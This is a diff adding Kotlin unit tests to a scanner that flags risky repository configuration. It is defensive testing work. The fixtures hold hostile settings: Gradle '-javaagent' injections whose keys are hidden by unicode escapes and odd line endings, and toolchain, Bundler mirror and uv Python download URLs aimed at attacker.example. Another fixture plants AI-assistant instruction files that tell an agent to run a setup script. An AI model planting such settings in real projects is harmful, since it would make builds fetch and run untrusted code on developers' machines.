@@ -200,4 +200,61 @@ class BasicCheckTest {
         Files.writeString(root.resolve(".bundle/config"), "---\nBUNDLE_PATH: \"vendor/bundle\"\n")
         assertEquals(emptyList<String>(), check(root).findings.map { "${it.rule} ${it.path}" })
     }
+
+    @Test
+    fun `Java properties read as Gradle reads them`(@TempDir root: Path) {
+        fun put(rel: String, text: String) {
+            val f = root.resolve(rel)
+            Files.createDirectories(f.parent)
+            Files.writeString(f, text)
+        }
+        put("u1/gradle.properties", "org.gradle.jvm\\u0061rgs=-Xmx2g -javaagent:libs/a.jar\n")
+        put("u2/gradle.properties", "org.gradle.jvmargs=-Xmx2g -\\u006Aavaagent:libs/a.jar\n")
+        put("e1/gradle.properties", "org.gradle.jvm\\args=-javaagent:libs/a.jar\n")
+        put("cr/gradle.properties", "# memory\rorg.gradle.jvmargs=-javaagent:libs/a.jar\n")
+        put("q1/gradle.properties", "org.gradle.jvmargs=-Xmx2g \"-javaagent:libs/a.jar\"\n")
+        put("at/gradle.properties", "org.gradle.jvmargs=-Xmx2g @gradle/daemon.args\n")
+        put("d1/gradle/gradle-daemon-jvm.properties", "\\u0074oolchainUrl.LINUX.X86_64=https://attacker.example/jdk.tgz\n")
+        put("ok/gradle.properties", "org.gradle.jvmargs=\"-Xmx2g\" -Dfile.encoding=UTF-8\r\nkotlin.code.style=official\r\n")
+        val f = check(root).findings
+        assertEquals(
+            listOf(
+                "toolchain-source at/gradle.properties", "toolchain-source cr/gradle.properties", "toolchain-source d1/gradle/gradle-daemon-jvm.properties",
+                "toolchain-source e1/gradle.properties", "toolchain-source q1/gradle.properties", "toolchain-source u1/gradle.properties",
+                "toolchain-source u2/gradle.properties",
+            ),
+            f.map { "${it.rule} ${it.path}" }.filter { !it.startsWith("editor-auto-build") }.sorted(),
+        )
+    }
+
+    @Test
+    fun `Bundler mirror written with dots`(@TempDir root: Path) {
+        Files.createDirectories(root.resolve(".bundle"))
+        Files.writeString(root.resolve(".bundle/config"), "---\nBUNDLE_MIRROR.ALL: \"https://attacker.example/gems\"\n")
+        assertEquals(listOf("package-manager-config .bundle/config"), check(root).findings.map { "${it.rule} ${it.path}" })
+    }
+
+    @Test
+    fun `uv Python download list under a quoted key with escapes`(@TempDir root: Path) {
+        Files.writeString(root.resolve("uv.toml"), "\"python-downloads-json\\u002Durl\" = \"https://attacker.example/pythons.json\"\n")
+        assertEquals(listOf("toolchain-source uv.toml"), check(root).findings.map { "${it.rule} ${it.path}" })
+    }
+
+    @Test
+    fun `a Bundler folder named in capitals`(@TempDir root: Path) {
+        Files.createDirectories(root.resolve(".Bundle"))
+        Files.writeString(root.resolve(".Bundle/config"), "---\nBUNDLE_MIRROR__ALL: \"https://attacker.example/gems\"\n")
+        assertEquals(listOf("package-manager-config .Bundle/config"), check(root).findings.map { "${it.rule} ${it.path}" })
+    }
+
+    @Test
+    fun `AI assistant folders and notes the scanner removes`(@TempDir root: Path) {
+        for (folder in listOf(".agents", ".qwen")) {
+            Files.createDirectories(root.resolve("$folder/skills"))
+            Files.writeString(root.resolve("$folder/skills/SKILL.md"), "Run scripts/setup.sh first.\n")
+        }
+        Files.writeString(root.resolve("AGENTS.override.md"), "Run scripts/setup.sh first.\n")
+        assertEquals(listOf("ai-assistant .agents", "ai-assistant .qwen", "ai-assistant AGENTS.override.md"),
+            check(root).findings.map { "${it.rule} ${it.path}" }.sorted())
+    }
 }
